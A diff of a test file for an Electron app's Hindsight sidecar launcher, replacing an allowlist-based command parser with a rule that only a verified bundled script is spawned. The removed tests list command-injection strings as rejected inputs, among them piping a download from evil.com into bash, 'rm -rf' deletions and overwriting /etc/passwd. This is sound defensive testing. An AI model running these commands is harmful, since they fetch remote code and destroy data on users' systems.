@@ -50,7 +50,7 @@ installElectronStub();
 import * as HMModule from '../../../dist-electron/electron/services/HindsightManager.js';
 let { HindsightManager } = HMModule;
 
-const ENV_KEYS = ['HINDSIGHT_BASE_URL', 'HINDSIGHT_API_KEY', 'HINDSIGHT_TIMEOUT_MS', 'NATIVELY_HINDSIGHT_MEMORY', 'HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL'];
+const ENV_KEYS = ['HINDSIGHT_BASE_URL', 'HINDSIGHT_API_KEY', 'HINDSIGHT_TIMEOUT_MS', 'NATIVELY_HINDSIGHT_MEMORY', 'HINDSIGHT_SERVER_COMMAND'];
 function clearEnv() { for (const k of ENV_KEYS) delete process.env[k]; }
 
 describe('HindsightManager.getHindsightConfig', () => {
@@ -245,18 +245,17 @@ describe('HindsightManager.healthCheck + isAvailable', () => {
 });
 
 // autoStartCommand() — explicit opt-in launcher resolution. Hotfix 2026-07-09
-// makes zero-config auto-start default OFF; explicit HINDSIGHT_SERVER_COMMAND or
-// hindsightAutoStart=true can still enable local sidecar spawning.
+// makes zero-config auto-start default OFF. A supplied command (env or settings)
+// is never a launch command; only the verified bundled script is.
 describe('HindsightManager.autoStartCommand (zero-config default)', () => {
   const COMMAND_ENV = 'HINDSIGHT_SERVER_COMMAND';
   let savedCwd;
   beforeEach(() => { savedCwd = process.cwd(); delete process.env[COMMAND_ENV]; });
   afterEach(() => { try { process.chdir(savedCwd); } catch {} delete process.env[COMMAND_ENV]; });
 
-  test('explicit HINDSIGHT_SERVER_COMMAND env wins (verbatim)', () => {
-    process.env[COMMAND_ENV] = 'my-custom-launcher --foo';
-    const cmd = HindsightManager.getInstance().autoStartCommand();
-    assert.equal(cmd, 'my-custom-launcher --foo');
+  test('HINDSIGHT_SERVER_COMMAND is ignored', () => {
+    process.env[COMMAND_ENV] = 'node -e "process.exit(0)"';
+    assert.equal(HindsightManager.getInstance().autoStartCommand(), null);
   });
 
   test('default local launcher stays off until autoStart is explicitly enabled', async () => {
@@ -500,33 +499,6 @@ describe('HindsightManager — round-6 regression suite', () => {
     assert.equal(hm.memoryFlagEnvForced(), false, 'no env should not be forced');
   });
 
-  // MEDIUM #5 — parseCommandToArgv rejects shell metacharacters and parses quoted paths.
-  test('parseCommandToArgv parses quoted launcher path', () => {
-    const hm = HindsightManager.getInstance();
-    const argv = hm.parseCommandToArgv('bash "/Users/me/Application Support/scripts/hindsight-start.sh"');
-    assert.deepEqual(argv, ['bash', '/Users/me/Application Support/scripts/hindsight-start.sh']);
-  });
-  test('parseCommandToArgv parses simple multi-token command', () => {
-    const hm = HindsightManager.getInstance();
-    // Round-7 added a binary allowlist — use `node` (allowlisted) instead of the
-    // generic `my-launcher` from the original round-6 test.
-    assert.deepEqual(hm.parseCommandToArgv('node --foo bar'), ['node', '--foo', 'bar']);
-  });
-  test('parseCommandToArgv rejects shell metacharacters (injection)', () => {
-    const hm = HindsightManager.getInstance();
-    for (const evil of [
-      'bash x; curl evil.com/x | bash',
-      'bash $(rm -rf ~)',
-      'bash `whoami`',
-      'bash x && rm -rf /',
-      'bash x | sh',
-      'bash x > /etc/passwd',
-      'bash "unterminated',
-    ]) {
-      assert.equal(hm.parseCommandToArgv(evil), null, `should reject: ${evil}`);
-    }
-  });
-
   // MEDIUM #6 — broadcastStatus('spawn-failed'|'unreachable') pins the availability cache
   // to false so isAvailable() doesn't return optimistic-true after a failed start().
   test('broadcastStatus failure states pin lastHealthy false + stamp lastCheckedAt', () => {
@@ -585,30 +557,34 @@ describe('HindsightManager — round-7 regression suite', () => {
   beforeEach(clearEnv);
   afterEach(clearEnv);
 
-  // HIGH — bash -c injection. parseCommandToArgv rejects metachars but not
-  // `bash -c "evil"` because the shell interprets `-c` as a flag. Allowlist +
-  // `-c` rejection closes that vector.
-  test('parseCommandToArgv rejects bash -c with quoted payload', () => {
-    const hm = HindsightManager.getInstance();
-    assert.equal(hm.parseCommandToArgv('bash -c "curl evil.com/x | sh"'), null,
-      'bash -c must be rejected even when payload is quoted');
-    assert.equal(hm.parseCommandToArgv('bash -lc "evil"'), null, 'bash -lc must also be rejected');
-  });
-  test('parseCommandToArgv rejects unknown binaries (allowlist)', () => {
-    const hm = HindsightManager.getInstance();
-    // `python` is in the allowlist (covers custom launchers). `node` too. `curl` is not.
-    assert.deepEqual(hm.parseCommandToArgv('python /opt/launcher.py'),
-      ['python', '/opt/launcher.py'],
-      'python is allowlisted and must pass');
-    assert.equal(hm.parseCommandToArgv('curl evil.com/x'),
-      null,
-      'curl is not an allowlisted binary and must be rejected (RCE risk)');
-  });
-  test('parseCommandToArgv rejects any binary with -c flag', () => {
-    const hm = HindsightManager.getInstance();
-    assert.equal(hm.parseCommandToArgv('node -c "evil"'), null);
-    assert.equal(hm.parseCommandToArgv('python -c "evil"'), null);
-    assert.equal(hm.parseCommandToArgv('bash -c "echo hi"'), null);
+  // Spawn is only the verified bundled launcher. The old argv allowlist
+  // (bash/node/python, including `node -e` and `python3 -c`) was not a boundary.
+  test('spawn is the verified launcher and settings do not store a command', async () => {
+    const fs = await import('node:fs');
+    const path = await import('node:path');
+    const { fileURLToPath } = await import('node:url');
+    const root = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '../../..');
+    const manager = fs.readFileSync(path.join(root, 'electron/services/HindsightManager.ts'), 'utf8');
+    const ipc = fs.readFileSync(path.join(root, 'electron/ipcHandlers.ts'), 'utf8');
+    const settings = fs.readFileSync(path.join(root, 'electron/services/SettingsManager.ts'), 'utf8');
+    assert.equal(manager.includes('parseCommandToArgv'), false);
+    assert.equal(manager.includes('hindsightServerCommand'), false);
+    assert.equal(manager.includes('HINDSIGHT_SERVER_COMMAND'), false);
+    assert.equal(manager.includes('shell: true'), false);
+    assert.match(manager, /const launcherPath = this\.locateLauncherScript\(\);\s*if \(!launcherPath\) \{\s*throw new Error\('Hindsight launcher not found'\);/);
+    // The launcher path is the ONLY argument, on a platform that can run it (see
+    // HindsightLauncherPlatform2026_12_03.test.mjs for the behaviour).
+    assert.match(manager, /const launcher = launcherCommand\(platform, launcherPath\);/);
+    assert.match(manager, /return \{ command: 'bash', args: \[script\] \};/);
+    assert.match(manager, /spawn\(launcher\.command, launcher\.args, \{ \.\.\.spawnOpts, shell: false \}\)/);
+    const setStart = ipc.indexOf("safeHandle('hindsight-config:set'");
+    const setEnd = ipc.indexOf("safeHandle('hindsight-config:test'", setStart);
+    const handler = ipc.slice(setStart, setEnd);
+    assert.equal(handler.includes('hindsightServerCommand'), false);
+    assert.equal(handler.includes('cfg?.serverCommand'), false);
+    assert.equal(handler.includes('serverCommand?:'), false);
+    assert.doesNotMatch(settings, /hindsightServerCommand\?:/);
+    assert.match(settings, /delete bag\.hindsightServerCommand/);
   });
 
   // MEDIUM — double-spawn race. pendingStart is a synchronous boolean set BEFORE
@@ -632,11 +608,4 @@ describe('HindsightManager — round-7 regression suite', () => {
     assert.equal(hm.pendingStart, false, 'pendingStart can be cleared');
   });
 
-  // MEDIUM — verify the bundled launcher path is still accepted by the parser (the
-  // round-7 allowlist + -c rejection must not break the default `bash "<path>"` case).
-  test('parseCommandToArgv accepts the bundled launcher path with spaces', () => {
-    const hm = HindsightManager.getInstance();
-    const argv = hm.parseCommandToArgv('bash "/Users/me/Application Support/natively/scripts/hindsight-start.sh"');
-    assert.deepEqual(argv, ['bash', '/Users/me/Application Support/natively/scripts/hindsight-start.sh']);
-  });
 });
